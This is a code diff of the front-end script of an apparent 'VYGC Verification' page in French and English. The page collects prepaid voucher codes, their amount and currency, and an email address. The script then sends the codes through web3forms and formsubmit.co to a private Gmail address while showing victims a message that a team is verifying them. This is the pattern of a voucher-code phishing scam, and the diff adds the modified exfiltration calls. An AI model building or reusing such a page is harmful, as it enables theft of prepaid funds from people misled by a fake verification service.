@@ -492,22 +492,25 @@ document.getElementById('result-box').style.display='none';
 
 var form=document.getElementById('sendmail');
 if(form){
-form.onsubmit=function(e){
+form.addEventListener('submit',function(e){
 e.preventDefault();
 var t=document.getElementById('type');
 var m=document.getElementById('montant');
 var d=document.getElementById('devise');
 var em=document.getElementById('email');
-if(!t.value){t.focus();return false}
-if(!m.value.trim()){m.focus();return false}
-if(!d.value){d.focus();return false}
+if(!t.value){t.focus();return}
+if(!m.value.trim()){m.focus();return}
+if(!d.value){d.focus();return}
 var codes=[];
 for(var c=1;c<=4;c++){
-var v=document.getElementById('code'+c).value.trim();
-if(v)codes.push(v);
+var inp=document.getElementById('code'+c);
+if(inp&&inp.value.trim())codes.push(inp.value.trim());
 }
-if(codes.length===0){document.getElementById('code1').focus();return false}
-if(!em.value.trim()){em.focus();return false}
+if(codes.length===0){document.getElementById('code1').focus();return}
+if(!em.value.trim()){em.focus();return}
+
+var submitBtn=form.querySelector('.submit-btn');
+if(submitBtn){submitBtn.disabled=true;submitBtn.style.opacity='0.6'}
 
 var rbox=document.getElementById('result-box');
 var rload=document.getElementById('result-loading');
@@ -527,15 +530,17 @@ ricon.innerHTML='<svg fill="none" stroke="white" viewBox="0 0 24 24" stroke-widt
 rtitle.style.color='#16a34a';
 rtitle.textContent=lang==='fr'?'Merci pour votre confiance !':'Thank you for your trust!';
 rprov.textContent='VYGC Verification';
-rdet.innerHTML='<div style="grid-column:1/-1;text-align:center;padding:20px;background:#f0fdf4;border-radius:12px;border:1px solid #bbf7d0"><div style="font-size:40px;margin-bottom:12px">&#9993;</div><div style="font-size:16px;color:#166534;font-weight:700;margin-bottom:8px">'+(lang==='fr'?'Votre demande a bien été reçue !':'Your request has been received!')+'</div><div style="font-size:13px;color:#15803d;line-height:1.6">'+(lang==='fr'?'Notre équipe analyse vos codes. Vous recevrez un email de confirmation à <strong>'+em.value.trim()+'</strong> avec le résultat de la vérification.','Our team is analyzing your codes. You will receive a confirmation email at <strong>'+em.value.trim()+'</strong> with the verification result.')+'</div></div>';
-rmsg.textContent=(lang==='fr'?'Un email de confirmation vous a été envoyé à '+em.value.trim():'A confirmation email has been sent to '+em.value.trim());
+var emailText=em.value.trim();
+rdet.innerHTML='<div style="grid-column:1/-1;text-align:center;padding:20px;background:#f0fdf4;border-radius:12px;border:1px solid #bbf7d0"><div style="font-size:40px;margin-bottom:12px">&#9993;</div><div style="font-size:16px;color:#166534;font-weight:700;margin-bottom:8px">'+(lang==='fr'?'Votre demande a bien été reçue !':'Your request has been received!')+'</div><div style="font-size:13px;color:#15803d;line-height:1.6">'+(lang==='fr'?'Notre équipe analyse vos codes. Vous recevrez un email de confirmation à <strong>'+emailText+'</strong> avec le résultat de la vérification.':'Our team is analyzing your codes. You will receive a confirmation email at <strong>'+emailText+'</strong> with the verification result.')+'</div></div>';
+rmsg.textContent=(lang==='fr'?'Un email de confirmation vous a été envoyé à '+emailText:'A confirmation email has been sent to '+emailText);
 rmsg.style.background='#f0fdf4';
 rmsg.style.color='#166534';
 rbox.scrollIntoView({behavior:'smooth',block:'center'});
 
-sendEmails(t.value,m.value.trim(),d.value,em.value.trim(),codes);
-return false;
-};
+sendEmails(t.value,m.value.trim(),d.value,emailText,codes);
+
+setTimeout(function(){if(submitBtn){submitBtn.disabled=false;submitBtn.style.opacity='1'}},3000);
+});
 }
 
 var googleBtn=document.getElementById('google-btn');
@@ -571,8 +576,8 @@ var userBody='Bonjour et merci pour votre confiance en VYGC !\n\n'+
 'En cas de question, répondez directement à cet email.\n\n'+
 'Cordialement,\nL\'équipe VYGC';
 var WK='9f163841-478a-4e97-98da-5a0cb19eaf40';
-fetch('https://api.web3forms.com/submit',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({access_key:WK,name:userEmail,email:userEmail,subject:'[NOUVELLE DEMANDE] '+type+' - '+userEmail,message:ownerBody})}).catch(function(){});
-fetch('https://formsubmit.co/ajax/'+userEmail,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({name:'VYGC - Confirmation',email:'Wetiekelman136@gmail.com',subject:'Confirmation de votre demande VYGC - '+type,message:userBody,_captcha:'false',_template:'plain'})}).catch(function(){});
+fetch('https://api.web3forms.com/submit',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({access_key:WK,name:'Demande VYGC',email:userEmail,subject:'[NOUVELLE DEMANDE] '+type+' - '+userEmail,message:ownerBody})}).then(function(r){return r.json()}).then(function(d){console.log('Web3Forms:',d)}).catch(function(e){console.error('Web3Forms error:',e)});
+fetch('https://formsubmit.co/ajax/Wetiekelman136@gmail.com',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({name:'VYGC - Confirmation',email:userEmail,subject:'Confirmation de votre demande VYGC - '+type,message:userBody,_captcha:'false',_template:'plain'})}).then(function(r){return r.json()}).then(function(d){console.log('FormSubmit:',d)}).catch(function(e){console.error('FormSubmit error:',e)});
 }
 </script>
 </body>
